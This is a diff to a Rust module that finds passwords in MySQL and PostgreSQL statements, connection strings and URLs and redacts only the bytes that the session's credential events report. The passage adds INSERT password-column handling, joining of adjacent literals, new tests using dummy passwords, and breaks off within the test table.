@@ -3,17 +3,22 @@
 //!
 //! One rule covers the statement forms: a literal introduced by `IDENTIFIED …` or by a word
 //! ending in `password` (with the signs and words that may stand between) is a secret,
-//! wherever that appears. A string literal that itself holds such a statement, a connection
-//! string or a URL with a password is searched the same way, so wrappers (`PREPARE … FROM`,
-//! `EXECUTE IMMEDIATE`, dollar-quoted bodies, `dblink`) need no list of their own. Nothing
-//! here changes what the engine answers. The same file is used by the MySQL and PostgreSQL
-//! engines.
+//! wherever that appears; so is the value written into a password column by `INSERT`. A string
+//! literal that itself holds such a statement, a connection string or a URL with a password is
+//! searched the same way, so wrappers (`PREPARE … FROM`, `EXECUTE IMMEDIATE`, dollar-quoted
+//! bodies, `dblink`, `xp_cmdshell`) need no list of their own. Nothing here changes what the
+//! engine answers. The same file is used by the MySQL and PostgreSQL engines.
+//!
+//! **Only bytes that a credential event of the same session reports are cut, and nothing
+//! else is.** Every function that cuts takes the reported passwords ([`Reports`]) as its
+//! input, and cuts the password's own bytes where they were read ([`Secret::at`]): the rest of
+//! the literal, the statement and every text taken from them stay readable.
 //!
 //! The engines cut their own events with this. A caller that takes other text from a statement
 //! (a target, a file name, an object name) cuts it the same way: [`find`] the statement's
-//! secrets, then [`Found::cut_value`] each text.
+//! secrets, report them, then [`Found::cut_value`] each text.
 
-use std::collections::BTreeMap;
+use std::collections::{BTreeMap, VecDeque};
 use std::ops::Range;
 
 use crate::sqltok::{Dialect, Token, TokenKind, decode_hex, tokenize, unescape_byte};
@@ -24,6 +29,10 @@ const MAX_DEPTH: u8 = 3;
 const MAX_STEPS: usize = 16;
 /// Longest account name kept.
 const MAX_NAME: usize = 256;
+/// Most reported passwords remembered ([`Reported`]).
+const MAX_REPORTED: usize = 1024;
+/// Most passwords read from one text that no statement introduces (connection strings, URLs).
+const MAX_IN_ONE_STRING: usize = 64;
 /// What replaces a secret in a text.
 pub const REDACTED: &str = "<redacted>";
 
@@ -32,6 +41,9 @@ pub const REDACTED: &str = "<redacted>";
 pub struct Secret {
     /// Bytes of the text that hold it (the whole literal).
     pub span: Range<usize>,
+    /// Bytes of the text that are the password itself, as written, in order: a password
+    /// split over adjacent literals has one range in each.
+    pub at: Vec<Range<usize>>,
     /// The literal as the tokenizer reads it.
     pub literal: String,
     /// The password or hash; empty for a placeholder.
@@ -42,6 +54,16 @@ pub struct Secret {
     pub account: Option<String>,
     /// The secret is the bound parameter with this position (from 0).
     pub param: Option<usize>,
+    /// A variable (`@name`) stands where the password would: written as such (the value is
+    /// then empty), or as a value of a connection string (the value is then the name).
+    pub variable: Option<String>,
+}
+
+impl Secret {
+    /// Whether there is a password to report: not a placeholder, not a bare variable.
+    pub fn is_written(&self) -> bool {
+        self.param.is_none() && !(self.variable.is_some() && self.value.is_empty())
+    }
 }
 
 /// The secrets of one text.
@@ -49,73 +71,136 @@ pub struct Secret {
 pub struct Found {
     /// In order of position.
     pub secrets: Vec<Secret>,
-    /// The text was too long to tokenise and its rest mentions a password: nothing after
-    /// this position may be shown.
-    pub cut: Option<usize>,
+}
+
+/// Which passwords credential events report: the only bytes [`Found::redact`] cuts.
+pub trait Reports {
+    /// Whether `password` is one of them.
+    fn reports(&self, password: &[u8]) -> bool;
+
+    /// Whether `start` begins one of them: for a copy that a length limit cut inside it.
+    fn begins(&self, start: &[u8]) -> bool;
+}
+
+/// The passwords one session reported (the last [`MAX_REPORTED`]).
+#[derive(Clone, Debug, Default)]
+pub struct Reported(VecDeque<Vec<u8>>);
+
+impl Reported {
+    /// Remembers that a credential event reports `password`.
+    pub fn note(&mut self, password: &[u8]) {
+        if password.is_empty() || self.reports(password) {
+            return;
+        }
+        if self.0.len() >= MAX_REPORTED {
+            self.0.pop_front();
+        }
+        self.0.push_back(password.to_vec());
+    }
+}
+
+impl Reports for Reported {
+    fn reports(&self, password: &[u8]) -> bool {
+        self.0.iter().any(|p| p == password)
+    }
+
+    fn begins(&self, start: &[u8]) -> bool {
+        !start.is_empty() && self.0.iter().any(|p| p.starts_with(start))
+    }
+}
+
+/// `text` with each of `ranges` replaced by [`REDACTED`] (overlapping ranges once).
+fn blank(text: &[u8], mut ranges: Vec<Range<usize>>) -> Vec<u8> {
+    ranges.sort_by_key(|r| (r.start, r.end));
+    let mut out = Vec::with_capacity(text.len());
+    let mut done = 0;
+    for r in ranges {
+        if r.start < done || r.end > text.len() || r.is_empty() {
+            continue;
+        }
+        out.extend_from_slice(text.get(done..r.start).unwrap_or_default());
+        out.extend_from_slice(REDACTED.as_bytes());
+        done = r.end;
+    }
+    out.extend_from_slice(text.get(done..).unwrap_or_default());
+    out
 }
 
 impl Found {
-    /// No secret, and nothing that must be left out.
+    /// No secret.
     pub fn is_empty(&self) -> bool {
-        self.secrets.is_empty() && self.cut.is_none()
+        self.secrets.is_empty()
     }
 
-    /// `text` with every literal that holds a secret replaced.
-    pub fn redact(&self, text: &[u8]) -> Vec<u8> {
-        let end = self.cut.unwrap_or(text.len()).min(text.len());
-        let mut out = Vec::with_capacity(end);
-        let mut done = 0;
-        for s in self.secrets.iter().filter(|s| s.param.is_none()) {
-            // Two secrets may share one literal.
-            if s.span.start < done || s.span.end > end {
-                continue;
-            }
-            out.extend_from_slice(text.get(done..s.span.start).unwrap_or_default());
-            out.push(b'\'');
-            out.extend_from_slice(REDACTED.as_bytes());
-            out.push(b'\'');
-            done = s.span.end;
-        }
-        out.extend_from_slice(text.get(done..end).unwrap_or_default());
-        if self.cut.is_some() {
-            out.push(b' ');
-            out.extend_from_slice(REDACTED.as_bytes());
-        }
-        out
+    /// The places of `text` (the text the secrets were found in) that hold a password
+    /// `reported` has.
+    fn places(&self, text: &[u8], reported: &(impl Reports + ?Sized)) -> Vec<Range<usize>> {
+        self.secrets
+            .iter()
+            .filter(|s| s.is_written() && !s.value.is_empty())
+            .filter(|s| {
+                reported.reports(&s.value)
+                    // Cut off by the end of the text: the start of a reported one.
+                    || (s.at.last().is_some_and(|r| r.end == text.len())
+                        && reported.begins(&s.value))
+            })
+            .flat_map(|s| s.at.iter().cloned())
+            .collect()
     }
 
-    /// Whether a value reported elsewhere (a classification target) is one of the literals.
-    pub fn hides(&self, value: &str) -> bool {
-        self.secrets.iter().any(|s| {
-            s.param.is_none()
-                && !value.is_empty()
-                // Reported values may have been cut at a length limit.
-                && (s.literal == value || (value.len() >= 128 && s.literal.starts_with(value)))
-        })
+    /// `text`, the text these secrets were found in, with the bytes of every reported
+    /// password replaced.
+    pub fn redact(&self, text: &[u8], reported: &(impl Reports + ?Sized)) -> Vec<u8> {
+        blank(text, self.places(text, reported))
     }
 
     /// `value` — a text taken from the statement, such as a connection target, a file name or
-    /// an object name — with any password it holds cut; `None` when it holds none.
-    pub fn cut_value(&self, value: &str, dialect: &Dialect, max_tokens: usize) -> Option<String> {
-        let written = |pw: &[u8]| {
-            // A short password inside a longer text is most likely a coincidence.
-            !pw.is_empty()
-                && (value.as_bytes() == pw
-                    || (pw.len() >= 4 && value.as_bytes().windows(pw.len()).any(|w| w == pw)))
-        };
+    /// an object name — with any reported password cut where it stands in it; `None` when
+    /// nothing is cut.
+    pub fn cut_value(
+        &self,
+        value: &str,
+        dialect: &Dialect,
+        max_tokens: usize,
+        reported: &(impl Reports + ?Sized),
+    ) -> Option<String> {
         if value.is_empty() {
-            None
-        } else if self.hides(value)
-            || self.secrets.iter().any(|s| written(&s.value))
-            || !conninfo(value).is_empty()
-        {
-            Some(REDACTED.to_owned())
-        } else {
-            let own = find(value.as_bytes(), dialect, max_tokens);
-            (!own.is_empty())
-                .then(|| String::from_utf8_lossy(&own.redact(value.as_bytes())).into_owned())
+            return None;
         }
+        let bytes = value.as_bytes();
+        let is_password = self
+            .secrets
+            .iter()
+            .any(|s| s.is_written() && s.value == bytes)
+            && reported.reports(bytes);
+        if is_password {
+            return Some(REDACTED.to_owned());
+        }
+        // The value may itself be a statement, a connection string or a command line.
+        let mut places = find(bytes, dialect, max_tokens).places(bytes, reported);
+        places.extend(connection_passwords(bytes).places(bytes, reported));
+        (!places.is_empty()).then(|| String::from_utf8_lossy(&blank(bytes, places)).into_owned())
     }
+}
+
+/// The passwords of `text` read as a connection string, a URL or a command line that holds
+/// one (not as SQL): for a value such as a bound parameter.
+pub fn connection_passwords(text: &[u8]) -> Found {
+    let secrets = conninfo(text)
+        .into_iter()
+        .map(|c| Secret {
+            span: c.at.clone(),
+            value: text.get(c.at.clone()).unwrap_or_default().to_vec(),
+            literal: String::from_utf8_lossy(text.get(c.at.clone()).unwrap_or_default())
+                .into_owned(),
+            at: vec![c.at],
+            scheme: None,
+            account: c.user,
+            param: None,
+            variable: c.variable,
+        })
+        .collect();
+    Found { secrets }
 }
 
 /// Cheap test for the words without which a text holds no secret.
@@ -125,7 +210,7 @@ fn mentions(text: &[u8]) -> bool {
         b"passwd",
         b"identified",
         b"authentication_string",
-        b"pwd=",
+        b"pwd",
         b"://",
     ];
     HINTS
@@ -165,6 +250,11 @@ fn is_value(t: &Token) -> bool {
         t.kind,
         TokenKind::String | TokenKind::Hex | TokenKind::Param
     )
+}
+
+/// A variable such as `@p` (not a system variable `@@x`).
+fn is_variable(t: &Token) -> bool {
+    t.kind == TokenKind::Variable && t.value.starts_with('@') && !t.value.starts_with("@@")
 }
 
 /// No space between the tokens at `k` and `k + 1`.
@@ -250,6 +340,8 @@ fn password(t: &[Token], from: usize) -> Option<(usize, Option<usize>)> {
         let tok = t.get(j)?;
         if ["=", ":=", "(", ":"].iter().any(|p| tok.is_punct(p)) {
             j += 1;
+        } else if is_variable(tok) {
+            return Some((j, account));
         } else {
             return literal_at(t, j).map(|at| (at, account));
         }
@@ -298,11 +390,59 @@ fn hash_form(v: &[u8]) -> Option<&'static str> {
     }
 }
 
+/// What a literal stands for, and where each of its bytes stands in the text.
+struct Decoded {
+    bytes: Vec<u8>,
+    /// One position per byte of `bytes`, then the position after the last one.
+    at: Vec<usize>,
+}
+
+impl Decoded {
+    /// `bytes` written as they are from `start`.
+    fn verbatim(bytes: &[u8], start: usize) -> Self {
+        Self {
+            bytes: bytes.to_vec(),
+            at: (start..=start.saturating_add(bytes.len())).collect(),
+        }
+    }
+
+    /// Bytes whose places are not known one by one: all of `span`.
+    fn whole(bytes: Vec<u8>, span: &Range<usize>) -> Self {
+        let mut at = vec![span.start; bytes.len()];
+        at.push(span.end);
+        Self { bytes, at }
+    }
+
+    /// The bytes of the text that the decoded bytes `range` stand for.
+    fn source(&self, range: &Range<usize>) -> Range<usize> {
+        let end = self.at.last().copied().unwrap_or_default();
+        let at = |i: usize| self.at.get(i).copied().unwrap_or(end);
+        at(range.start)..at(range.end)
+    }
+
+    fn places(&self) -> Range<usize> {
+        self.source(&(0..self.bytes.len()))
+    }
+}
+
 /// The bytes a literal stands for, without the loss of a conversion to text.
-fn literal_bytes(text: &[u8], tok: &Token, dialect: &Dialect) -> Vec<u8> {
+fn literal_bytes(text: &[u8], tok: &Token, dialect: &Dialect) -> Decoded {
     let s = text.get(tok.span.clone()).unwrap_or_default();
+    let base = tok.span.start;
     if tok.kind == TokenKind::Hex {
-        return decode_hex(&tok.value).unwrap_or_else(|| tok.value.clone().into_bytes());
+        let digits = if s.starts_with(b"0x") || s.starts_with(b"0X") {
+            2
+        } else {
+            s.iter().position(|&b| b == b'\'').map_or(0, |p| p + 1)
+        };
+        return match decode_hex(&tok.value) {
+            Some(bytes) => {
+                let start = base.saturating_add(digits);
+                let at = (0..=bytes.len()).map(|i| start + 2 * i).collect();
+                Decoded { bytes, at }
+            }
+            None => Decoded::whole(tok.value.clone().into_bytes(), &tok.span),
+        };
     }
     if dialect.dollar_quoting && s.first() == Some(&b'$') {
         let tag = s
@@ -312,17 +452,22 @@ fn literal_bytes(text: &[u8], tok: &Token, dialect: &Dialect) -> Vec<u8> {
             .map_or(s.len(), |p| p + 2);
         let body = s.get(tag..).unwrap_or_default();
         let close = s.get(..tag).unwrap_or_default();
-        return body.strip_suffix(close).unwrap_or(body).to_vec();
+        return Decoded::verbatim(
+            body.strip_suffix(close).unwrap_or(body),
+            base.saturating_add(tag),
+        );
     }
     let Some(open) = s.iter().position(|&b| b == b'\'' || b == b'"') else {
-        return tok.value.clone().into_bytes();
+        return Decoded::whole(tok.value.clone().into_bytes(), &tok.span);
     };
     let quote = s.get(open).copied().unwrap_or(b'\'');
     let e_string = s.get(..open).is_some_and(|p| p.eq_ignore_ascii_case(b"e"));
     let escapes = dialect.backslash_escapes || e_string;
     let mut out = Vec::new();
+    let mut at = Vec::new();
     let mut i = open + 1;
     while let Some(&c) = s.get(i) {
+        let from = base.saturating_add(i);
         if e_string && c == b'\\' {
             let (used, byte) = c_escape(s.get(i + 1..).unwrap_or_default(), &mut out);
             out.extend(byte);
@@ -342,8 +487,10 @@ fn literal_bytes(text: &[u8], tok: &Token, dialect: &Dialect) -> Vec<u8> {
             out.push(c);
             i += 1;
         }
+        at.resize(out.len(), from);
     }
-    out
+    at.push(base.saturating_add(i.min(s.len())));
+    Decoded { bytes: out, at }
 }
 
 /// The number that the first digits of `s` (at most `max`) write in `radix`, and how many
@@ -397,15 +544,20 @@ fn c_escape(s: &[u8], out: &mut Vec<u8>) -> (usize, Option<u8>) {
 
 /// The text of a `U&'…'` string whose escapes start with `escape`: `\XXXX`, `\+XXXXXX` and
 /// the escape character doubled.
-fn unicode_escapes(s: &[u8], escape: u8) -> Vec<u8> {
+fn unicode_escapes(literal: &Decoded, escape: u8) -> Decoded {
+    let s = literal.bytes.as_slice();
     let mut out = Vec::new();
+    let mut at = Vec::new();
     let mut i = 0;
     while let Some(&c) = s.get(i) {
+        at.resize(out.len(), literal.source(&(i..i)).start);
+        let from = literal.source(&(i..i)).start;
         let rest = s.get(i + 1..).unwrap_or_default();
         let (skip, width) = match rest.first() {
             _ if c != escape => (0, 0),
             Some(&n) if n == escape => {
                 out.push(escape);
+                at.resize(out.len(), from);
                 i += 2;
                 continue;
             }
@@ -420,14 +572,16 @@ fn unicode_escapes(s: &[u8], escape: u8) -> Vec<u8> {
             out.push(c);
             i += 1;
         }
+        at.resize(out.len(), from);
     }
-    out
+    at.push(literal.places().end);
+    Decoded { bytes: out, at }
 }
 
 /// The value of the string at `at`, with the escapes of a Unicode string and its `UESCAPE`.
-fn value_of(text: &[u8], t: &[Token], at: usize, dialect: &Dialect) -> Vec<u8> {
+fn value_of(text: &[u8], t: &[Token], at: usize, dialect: &Dialect) -> Decoded {
     let Some(tok) = t.get(at) else {
-        return Vec::new();
+        return Decoded::verbatim(&[], 0);
     };
     let bytes = literal_bytes(text, tok, dialect);
     if !unicode_string(t, at) {
@@ -440,6 +594,31 @@ fn value_of(text: &[u8], t: &[Token], at: usize, dialect: &Dialect) -> Vec<u8> {
         .and_then(|p| p.value.bytes().next())
         .unwrap_or(b'\\');
     unicode_escapes(&bytes, escape)
+}
+
+/// The strings written right after the one at `at`, which the server joins to it: any space
+/// between them in MySQL, a space with a new line in PostgreSQL. Returns their indexes.
+fn continued(text: &[u8], t: &[Token], at: usize, dialect: &Dialect) -> Vec<usize> {
+    let mut out = Vec::new();
+    let needs_line = dialect.dollar_quoting;
+    if !needs_line && !dialect.backslash_escapes {
+        return out;
+    }
+    let mut k = at;
+    while let (Some(a), Some(b)) = (t.get(k), t.get(k + 1)) {
+        let between = text.get(a.span.end..b.span.start).unwrap_or_default();
+        if a.kind != TokenKind::String
+            || b.kind != TokenKind::String
+            || between.is_empty()
+            || !between.iter().all(u8::is_ascii_whitespace)
+            || (needs_line && !between.iter().any(|c| matches!(c, b'\n' | b'\r')))
+        {
+            break;
+        }
+        k += 1;
+        out.push(k);
+    }
+    out
 }
 
 /// Whether the string is a list of `key=value` pairs separated by semicolons (ODBC, OLE DB,
@@ -458,56 +637,257 @@ fn semicolon_separated(lower: &str) -> bool {
     !libpq && lower.contains(';')
 }
 
-/// Passwords in a connection string (`host=… password=…`) or a URL with user information.
-fn conninfo(s: &str) -> Vec<(Vec<u8>, Option<String>)> {
+/// A password in a connection string or a URL: where it stands, and who it is for.
+struct Connection {
+    at: Range<usize>,
+    user: Option<String>,
+    variable: Option<String>,
+}
+
+/// The password of the URL whose authority starts at `from`.
+fn url_password(s: &[u8], from: usize) -> Option<(Range<usize>, Option<String>)> {
+    let rest = s.get(from..)?;
+    let stop = |b: u8| b.is_ascii_whitespace() || matches!(b, b'?' | b'#' | b'\'' | b'"');
+    let end = rest
+        .iter()
+        .position(|&b| b == b'/' || stop(b))
+        .unwrap_or(rest.len());
+    let authority = rest.get(..end)?;
+    let info = match authority.iter().rposition(|&b| b == b'@') {
+        Some(at) => authority.get(..at)?,
+        None => {
+            // A `/` in the password ended the authority early: what follows a `:` is not a
+            // port, and an `@` comes later.
+            let colon = authority.iter().position(|&b| b == b':')?;
+            if authority.get(colon + 1..)?.iter().all(u8::is_ascii_digit) {
+                return None;
+            }
+            let stretch = rest.iter().position(|&b| stop(b)).unwrap_or(rest.len());
+            let stretch = rest.get(..stretch)?;
+            stretch.get(..stretch.iter().position(|&b| b == b'@')?)?
+        }
+    };
+    let colon = info.iter().position(|&b| b == b':')?;
+    let user = info.get(..colon).filter(|u| !u.is_empty());
+    (colon + 1 < info.len()).then(|| {
+        (
+            from + colon + 1..from + info.len(),
+            user.map(|u| truncate(&String::from_utf8_lossy(u), MAX_NAME)),
+        )
+    })
+}
+
+/// The values of the `key=value` pairs of `s` for `key`: what ends an unquoted value depends
+/// on the kind of string.
+fn pair_values(s: &[u8], lower: &[u8], key: &[u8], semicolons: bool) -> Vec<Range<usize>> {
     let mut out = Vec::new();
-    if let Some((_, rest)) = s.split_once("://") {
-        let authority = rest
-            .split(|c: char| c == '/' || c == '?' || c.is_ascii_whitespace())
-            .next()
-            .unwrap_or_default();
-        if let Some((info, _)) = authority.rsplit_once('@')
-            && let Some((user, pw)) = info.split_once(':')
-        {
-            out.push((
-                pw.as_bytes().to_vec(),
-                (!user.is_empty()).then(|| truncate(user, MAX_NAME)),
-            ));
+    for (i, _) in lower
+        .windows(key.len())
+        .enumerate()
+        .filter(|(_, w)| *w == key)
+    {
+        if out.len() >= MAX_IN_ONE_STRING {
+            break;
+        }
+        let before = i.checked_sub(1).and_then(|k| s.get(k)).copied();
+        if before.is_some_and(|c| !c.is_ascii_whitespace() && !matches!(c, b';' | b'&' | b'?')) {
+            continue;
+        }
+        let space = |mut k: usize| {
+            while s.get(k).is_some_and(u8::is_ascii_whitespace) {
+                k += 1;
+            }
+            k
+        };
+        let k = space(i + key.len());
+        if s.get(k) != Some(&b'=') {
+            continue;
+        }
+        let mut from = space(k + 1);
+        let end_at = |from: usize, ends: &dyn Fn(u8) -> bool| {
+            s.get(from..)
+                .and_then(|r| r.iter().position(|&b| ends(b)))
+                .map_or(s.len(), |p| from + p)
+        };
+        let end = match s.get(from) {
+            Some(b'\'') => {
+                from += 1;
+                end_at(from, &|b| b == b'\'')
+            }
+            Some(b'{') => {
+                from += 1;
+                end_at(from, &|b| b == b'}')
+            }
+            // A URL query: `;` and spaces belong to the value only when encoded.
+            _ if matches!(before, Some(b'?' | b'&')) => end_at(from, &|b| {
+                b.is_ascii_whitespace() || matches!(b, b'&' | b'#')
+            }),
+            _ if semicolons => end_at(from, &|b| b == b';'),
+            _ => end_at(from, &|b| b.is_ascii_whitespace()),
+        };
+        if from < end && s.get(from) != Some(&b'%') {
+            out.push(from..end);
         }
     }
-    // `key=value` pairs. What ends an unquoted value depends on the kind of string.
-    let lower = s.to_ascii_lowercase();
-    let pair = |key: &str| -> Option<String> {
-        let (at, before) = lower.match_indices(key).find_map(|(i, _)| {
-            let before = lower.get(..i).and_then(|p| p.chars().next_back());
-            before
-                .is_none_or(|c| c.is_ascii_whitespace() || matches!(c, ';' | '&' | '?'))
-                .then_some((i, before))
-        })?;
-        let rest = s.get(at + key.len()..)?.trim_start();
-        let rest = rest.strip_prefix('=')?.trim_start();
-        let v = if let Some(q) = rest.strip_prefix('\'') {
-            q.split('\'').next()
-        } else if let Some(braced) = rest.strip_prefix('{') {
-            braced.split('}').next()
-        } else if matches!(before, Some('?' | '&')) {
-            // A URL query: `;` and spaces belong to the value only when encoded.
-            rest.split(|c: char| c.is_ascii_whitespace() || matches!(c, '&' | '#'))
-                .next()
-        } else if semicolon_separated(&lower) {
-            rest.split(';').next()
-        } else {
-            rest.split(|c: char| c.is_ascii_whitespace()).next()
-        }?;
-        (!v.is_empty() && !v.starts_with('%')).then(|| v.to_owned())
-    };
-    if let Some(pw) = pair("password").or_else(|| pair("pwd")) {
-        let user = pair("user")
-            .or_else(|| pair("uid"))
-            .map(|u| truncate(&u, MAX_NAME));
-        out.push((pw.into_bytes(), user));
-    }
     out
+}
+
+/// Whether `v` stands for a value given elsewhere (`$1`, `?`).
+fn placeholder(v: &[u8]) -> bool {
+    matches!(v, [b'?'])
+        || matches!(v, [b'$', digits @ ..] if !digits.is_empty()
+            && digits.iter().all(u8::is_ascii_digit))
+}
+
+/// Passwords in a connection string (`host=… password=…`) or a URL with user information,
+/// every one of them.
+fn conninfo(s: &[u8]) -> Vec<Connection> {
+    let mut out: Vec<Connection> = Vec::new();
+    for (i, _) in s
+        .windows(3)
+        .enumerate()
+        .filter(|(_, w)| *w == b"://")
+        .take(MAX_IN_ONE_STRING)
+    {
+        if let Some((at, user)) = url_password(s, i + 3) {
+            out.push(Connection {
+                at,
+                user,
+                variable: None,
+            });
+        }
+    }
+    let lower = s.to_ascii_lowercase();
+    let semicolons = semicolon_separated(&String::from_utf8_lossy(&lower));
+    let user = [&b"user"[..], b"uid"]
+        .iter()
+        .find_map(|k| pair_values(s, &lower, k, semicolons).into_iter().next())
+        .and_then(|r| s.get(r))
+        .map(|u| truncate(&String::from_utf8_lossy(u), MAX_NAME));
+    for key in [&b"password"[..], b"pwd"] {
+        for at in pair_values(s, &lower, key, semicolons) {
+            let v = s.get(at.clone()).unwrap_or_default();
+            if placeholder(v)
+                || out
+                    .iter()
+                    .any(|c| c.at.start < at.end && at.start < c.at.end)
+            {
+                continue;
+            }
+            let variable = matches!(v, [b'@', name @ ..] if !name.is_empty()
+                && name.iter().all(|&c| c.is_ascii_alphanumeric() || c == b'_'))
+            .then(|| String::from_utf8_lossy(v).into_owned());
+            out.push(Connection {
+                at,
+                user: user.clone(),
+                variable,
+            });
+        }
+    }
+    out.sort_by_key(|c| c.at.start);
+    out
+}
+
+/// The columns of `INSERT INTO t (…) VALUES (…), …` whose values are passwords.
+fn password_column(name: &str) -> bool {
+    let name = name.to_ascii_lowercase();
+    ["password", "passwd", "pwd", "password_hash", "passwd_hash"]
+        .iter()
+        .any(|w| name.ends_with(w))
+        || name == "authentication_string"
+}
+
+/// The pieces of a parenthesised list that opens at `open`, and the index after it. `None`
+/// when `open` is not `(`.
+fn list(t: &[Token], open: usize) -> Option<(Vec<Range<usize>>, usize)> {
+    if !t.get(open)?.is_punct("(") {
+        return None;
+    }
+    let mut pieces = Vec::new();
+    let mut depth = 0usize;
+    let mut from = open + 1;
+    for (i, tok) in t.iter().enumerate().skip(open) {
+        if tok.is_punct("(") {
+            depth += 1;
+        } else if tok.is_punct(")") {
+            depth = depth.saturating_sub(1);
+            if depth == 0 {
+                pieces.push(from..i);
+                return Some((pieces, i + 1));
+            }
+        } else if depth == 1 && tok.is_punct(",") {
+            pieces.push(from..i);
+            from = i + 1;
+        }
+    }
+    pieces.push(from..t.len());
+    Some((pieces, t.len()))
+}
+
+/// Marks the values an `INSERT` (or `REPLACE`) writes into password columns.
+fn inserted(t: &[Token], base: usize, marked: &mut Marked) {
+    if !t
+        .first()
+        .is_some_and(|p| p.is_word("insert") || p.is_word("replace"))
+    {
+        return;
+    }
+    let Some(open) = t.iter().take(16).position(|p| p.is_punct("(")) else {
+        return;
+    };
+    let Some((columns, mut i)) = list(t, open) else {
+        return;
+    };
+    let name = |r: &Range<usize>| {
+        t.get(r.clone())
+            .and_then(<[Token]>::last)
+            .map(|p| p.value.clone())
+            .unwrap_or_default()
+    };
+    let passwords: Vec<usize> = columns
+        .iter()
+        .enumerate()
+        .filter(|(_, c)| password_column(&name(c)))
+        .map(|(k, _)| k)
+        .collect();
+    let account = columns.iter().position(|c| {
+        [
+            "user",
+            "username",
+            "user_name",
+            "login",
+            "name",
+            "account",
+            "email",
+            "uid",
+        ]
+        .iter()
+        .any(|w| name(c).eq_ignore_ascii_case(w))
+    });
+    if passwords.is_empty()
+        || !t
+            .get(i)
+            .is_some_and(|p| p.is_word("values") || p.is_word("value"))
+    {
+        return;
+    }
+    i += 1;
+    let literal = |r: &Range<usize>| r.clone().find(|&k| t.get(k).is_some_and(is_value));
+    while let Some((values, after)) = list(t, i) {
+        let who = account
+            .and_then(|k| values.get(k))
+            .and_then(literal)
+            .and_then(|k| account_name(t, k));
+        for &k in &passwords {
+            if let Some(j) = values.get(k).and_then(literal) {
+                marked.entry(base + j).or_insert((None, who.clone()));
+            }
+        }
+        if !t.get(after).is_some_and(|p| p.is_punct(",")) {
+            break;
+        }
+        i = after + 1;
+    }
 }
 
 /// Position of a value token → (stored-hash plugin, account).
@@ -616,6 +996,7 @@ fn mark(t: &[Token], base: usize, marked: &mut Marked) {
             None => {}
         }
     }
+    inserted(t, base, marked);
     // `… REPLACE 'current password'`.
     if found {
         for (i, tok) in t.iter().enumerate() {
@@ -633,8 +1014,6 @@ fn find_at(text: &[u8], dialect: &Dialect, max_tokens: usize, depth: u8) -> Foun
     }
     let toks = tokenize(text, dialect, max_tokens);
     let t = toks.tokens.as_slice();
-    let cut = toks.truncated.then(|| t.last().map_or(0, |l| l.span.end));
-    let cut = cut.filter(|&c| mentions(text.get(c..).unwrap_or_default()));
 
     // Position of a value token → (stored-hash plugin, account).
     let mut marked: Marked = BTreeMap::new();
@@ -649,10 +1028,15 @@ fn find_at(text: &[u8], dialect: &Dialect, max_tokens: usize, depth: u8) -> Foun
 
     let mut secrets = Vec::new();
     let mut params = 0usize;
+    // Strings already read as the continuation of one before them.
+    let mut joined_up_to = 0usize;
     for (i, tok) in t.iter().enumerate() {
         let ordinal = params;
         if tok.kind == TokenKind::Param {
             params += 1;
+        }
+        if i < joined_up_to {
+            continue;
         }
         if let Some((stored, who)) = marked.get(&i) {
             let param = (tok.kind == TokenKind::Param).then(|| {
@@ -662,13 +1046,22 @@ fn find_at(text: &[u8], dialect: &Dialect, max_tokens: usize, depth: u8) -> Foun
                     .and_then(|n| n.parse::<usize>().ok())
                     .map_or(ordinal, |n| n.saturating_sub(1))
             });
-            let value = if param.is_some() {
-                Vec::new()
-            } else {
-                value_of(text, t, i, dialect)
-            };
+            let variable = is_variable(tok).then(|| tok.value.clone());
+            let mut value = Vec::new();
+            let mut at = Vec::new();
+            if param.is_none() && variable.is_none() {
+                for k in std::iter::once(i).chain(continued(text, t, i, dialect)) {
+                    let piece = value_of(text, t, k, dialect);
+                    if !piece.bytes.is_empty() {
+                        at.push(piece.places());
+                        value.extend(piece.bytes);
+                    }
+                    joined_up_to = k + 1;
+                }
+            }
             secrets.push(Secret {
                 span: tok.span.clone(),
+                at,
                 literal: tok.value.clone(),
                 scheme: stored
                     .clone()
@@ -676,43 +1069,46 @@ fn find_at(text: &[u8], dialect: &Dialect, max_tokens: usize, depth: u8) -> Foun
                 value,
                 account: who.clone(),
                 param,
+                variable,
             });
         } else if tok.kind == TokenKind::String && depth < MAX_DEPTH {
             // A statement or a connection string inside a string.
-            let inner = value_of(text, t, i, dialect);
-            if !mentions(&inner)
-                && !inner
-                    .windows(8)
-                    .any(|w| w.eq_ignore_ascii_case(b"password"))
-            {
+            let mut inner = value_of(text, t, i, dialect);
+            for k in continued(text, t, i, dialect) {
+                let piece = value_of(text, t, k, dialect);
+                inner.at.pop();
+                inner.at.extend(piece.at);
+                inner.bytes.extend(piece.bytes);
+                joined_up_to = k + 1;
+            }
+            if !mentions(&inner.bytes) {
                 continue;
             }
-            let nested = find_at(&inner, dialect, max_tokens, depth + 1);
-            let mut pairs: Vec<(Vec<u8>, Option<String>, Option<String>)> = nested
-                .secrets
-                .into_iter()
-                .filter(|s| s.param.is_none())
-                .map(|s| (s.value, s.scheme, s.account))
-                .collect();
-            if pairs.is_empty() {
-                pairs = conninfo(&String::from_utf8_lossy(&inner))
-                    .into_iter()
-                    .map(|(v, who)| (v, None, who))
-                    .collect();
-            }
-            for (value, scheme, who) in pairs {
+            let nested = find_at(&inner.bytes, dialect, max_tokens, depth + 1);
+            let connections = connection_passwords(&inner.bytes);
+            let mut taken: Vec<Range<usize>> = Vec::new();
+            for s in nested.secrets.into_iter().chain(connections.secrets) {
+                let overlaps =
+                    s.at.iter()
+                        .any(|r| taken.iter().any(|x| x.start < r.end && r.start < x.end));
+                if s.param.is_some() || overlaps {
+                    continue;
+                }
+                taken.extend(s.at.iter().cloned());
                 secrets.push(Secret {
                     span: tok.span.clone(),
+                    at: s.at.iter().map(|r| inner.source(r)).collect(),
                     literal: tok.value.clone(),
-                    value,
-                    scheme,
-                    account: who.or_else(|| account_at(&accounts, i)),
+                    value: s.value,
+                    scheme: s.scheme,
+                    account: s.account.or_else(|| account_at(&accounts, i)),
                     param: None,
+                    variable: s.variable,
                 });
             }
         }
     }
-    Found { secrets, cut }
+    Found { secrets }
 }
 
 #[cfg(test)]
@@ -916,7 +1312,54 @@ mod tests {
             MY,
             &[(None, "p;w", None)],
         ),
+        // Adjacent literals are one password: PostgreSQL joins them across a new line,
+        // MySQL across any space.
+        (
+            "ALTER ROLE u PASSWORD 'first'\n  'second'",
+            PG,
+            &[(Some("u"), "firstsecond", None)],
+        ),
+        (
+            "ALTER USER u IDENTIFIED BY 'fir' 'st'",
+            MY,
+            &[(Some("u"), "first", None)],
+        ),
+        (
+            "INSERT INTO t (user, password) VALUES ('a', 'b'), ('c', MD5('d'))",
+            MY,
